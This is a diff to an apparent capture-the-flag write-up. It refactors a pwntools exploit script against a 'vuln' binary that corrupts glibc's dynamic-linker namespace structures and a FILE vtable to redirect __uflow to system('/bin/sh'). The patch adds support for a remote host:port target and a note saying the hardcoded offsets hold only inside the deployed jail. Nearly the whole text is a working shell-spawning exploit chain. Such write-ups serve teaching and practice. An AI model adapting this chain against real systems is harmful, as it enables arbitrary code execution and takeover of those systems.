@@ -287,58 +287,87 @@ from pwn import *
 import time
 
 context.arch = "amd64"
+context.log_level = "info"
 
 # glibc 2.43-2ubuntu2 x86_64
 STDIN_IN_LIBC  = 0x2128e0
 SYSTEM_OFF     = 0x5c560
-LD_DRIFT       = 0x18720     # ld_base - stdin (build constant)
+LD_DRIFT       = 0x18720     # ld_base - stdin (build constant, measured inside the jail)
 RG_IN_LD       = 0x3d000     # _rtld_global in ld
 VDSO_LM_IN_LD  = 0x3e8c0    # vdso link_map in ld
-NS_SIZE        = 0x70        # sizeof(struct link_namespaces)
+NS_SIZE        = 0x70        # sizeof(struct link_namespaces) in 2.43
 DL_NNS_OFF     = 0x700      # 16 * NS_SIZE
-LM_FROM_STDIN  = 0xe8e0     # libc link_map - stdin
-LM_LNS         = 0xe910     # libc_lm->l_ns - stdin
-FAKE_VT        = 0x200      # fake vtable at stdin + 0x200
-UFLOW_SLOT     = 0x28       # __uflow in _IO_jump_t
+FAKE_VT        = 0x200
+UFLOW_SLOT     = 0x28
 
-p = process("./vuln")
+# link_map offset from stdin — heap-allocated, not a symbol: measured
+# empirically inside the jail with Build/src/probe.c, not guaranteed on a
+# different binary/jail/runtime (see "Deriving the Offsets" below).
+LM_FROM_STDIN  = 0xe8e0
+LM_LNS         = 0xe910
 
-p.recvuntil(b"stdin: ")
-stdin_addr = int(p.recvline().strip(), 16)
-p.recvuntil(b"format:")
-p.recvline()
 
-libc_base = stdin_addr - STDIN_IN_LIBC
-libc_lm   = stdin_addr + LM_FROM_STDIN
-system    = libc_base + SYSTEM_OFF
-rg        = LD_DRIFT + RG_IN_LD
+def exploit(target=None):
+    if target:
+        p = remote(*target)
+    else:
+        p = process("./vuln")
 
-def wb(off, val):
-    p.sendline(f"{off} {val:02x}".encode())
+    p.recvuntil(b"stdin: ")
+    stdin_addr = int(p.recvline().strip(), 16)
+    p.recvuntil(b"format:")
+    p.recvline()
 
-def wq(off, val):
-    for i, b in enumerate(p64(val)):
-        wb(off + i, b)
+    libc_base = stdin_addr - STDIN_IN_LIBC
+    libc_lm   = stdin_addr + LM_FROM_STDIN
+    system    = libc_base + SYSTEM_OFF
+    rg        = LD_DRIFT + RG_IN_LD
 
-# Namespace injection
-wq(LD_DRIFT + VDSO_LM_IN_LD + 0x18, 0)  # unlink libc from ns0
-wb(LM_LNS, 1)                             # libc_lm->l_ns = 1
-wq(rg + NS_SIZE, libc_lm)                 # ns[1]._ns_loaded
-wb(rg + DL_NNS_OFF, 2)                    # dl_nns = 2
+    log.info(f"libc  = {hex(libc_base)}")
+    log.info(f"stdin = {hex(stdin_addr)}")
 
-# Fake vtable + trigger
-wq(FAKE_VT + UFLOW_SLOT, system)          # __uflow → system
-for i, b in enumerate(b"/bin/sh\x00"):
-    wb(i, b)                               # stdin → "/bin/sh"
-wq(0xd8, stdin_addr + FAKE_VT)            # vtable → fake
+    def wb(o, v):
+        p.sendline(f"{o} {v:02x}".encode())
 
-time.sleep(0.3)
-p.sendline(b"BREAK")
-time.sleep(0.3)
-p.sendline(b"id")
-print(p.recvline())
-p.interactive()
+    def wq(o, v):
+        for i, b in enumerate(p64(v)):
+            wb(o + i, b)
+
+    # namespace injection
+    wq(LD_DRIFT + VDSO_LM_IN_LD + 0x18, 0)   # unlink libc from ns0
+    wb(LM_LNS, 1)                              # libc_lm->l_ns = 1
+    wq(rg + NS_SIZE, libc_lm)                  # ns[1]._ns_loaded
+    wb(rg + DL_NNS_OFF, 2)                     # dl_nns = 2
+
+    # fake vtable + trigger
+    wq(FAKE_VT + UFLOW_SLOT, system)           # __uflow → system
+    for i, b in enumerate(b"/bin/sh\x00"):
+        wb(i, b)                                # stdin → "/bin/sh"
+    wq(0xd8, stdin_addr + FAKE_VT)             # vtable → fake
+
+    time.sleep(0.3)
+    p.sendline(b"BREAK")
+    time.sleep(0.3)
+    p.sendline(b"id")
+    log.success(p.recvline(timeout=3).decode().strip())
+    p.interactive()
+
+
+if __name__ == "__main__":
+    import sys
+    target = None
+    for arg in sys.argv[1:]:
+        if ":" in arg:
+            host, port = arg.rsplit(":", 1)
+            target = (host, int(port))
+    exploit(target=target)
 ```
+
+The hardcoded constants only hold against the deployed jail — `python3
+solve.py` with no argument falls back to a local `process("./vuln")`, where
+they will very likely cause a SIGSEGV, not a shell. Run it against the jail
+(`python3 solve.py host:port`) instead, or re-derive the constants for your
+own machine first (see below).
 
 ### Deriving the Offsets
 
